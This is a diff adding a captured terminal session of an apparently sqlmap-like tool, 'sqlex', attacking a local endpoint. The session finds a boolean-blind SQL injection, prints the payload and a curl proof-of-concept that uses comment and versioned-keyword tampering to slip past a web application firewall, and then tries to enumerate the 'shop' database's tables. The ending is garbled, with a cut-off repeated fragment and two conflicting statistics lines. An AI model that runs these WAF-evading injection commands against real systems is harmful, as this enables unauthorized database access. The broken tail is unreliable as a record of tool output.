@@ -1,0 +1,25 @@
+$ sqlex -u 'http://127.0.0.1:8000/mysql/waf?id=1' -t B -b --flush-session --skip-waf --tamper space2comment,versionedmorekeywords --threads 8 -D shop --tables
+
+[INFO] tamper chain: space2comment -> versionedmorekeywords
+[INFO] testing 'GET' parameter 'id'
+[SUCCESS] 'id' is vulnerable
+  Backend  : MySQL
+  Technique: boolean-based blind
+  Title    : AND boolean-based blind - WHERE or HAVING clause
+  Payload  :  AND 04707=4707
+  Evidence : true/false pair differentiated by Content Length, Page Ratio; 5 independent arithmetic conditions reproduced the split
+
+[POC] curl -sS -k -i 'http://127.0.0.1:8000/mysql/waf?id=1%2F%2A%2A%2F%2F%2A%2150000AND%2A%2F%2F%2A%2A%2F04707%3D4707'
+
+[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 2s; consider --tamper or --stealth
+[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 30s; consider --tamper or --stealth
+[THROTTLE] 3 consecutive blocked responses (HTTP 403) — backing off to 30s; consider --tamper or --stealth
+[INFO] database 'shop' tables:
+  [1] 
+
+[STATS] 634 requests in 633.5s | 25 blocked
+der --tamper or --stealth
+[INFO] database 'shop' tables:
+  [1] 
+
+[STATS] 62 requests in 900.0s | 35 blocked
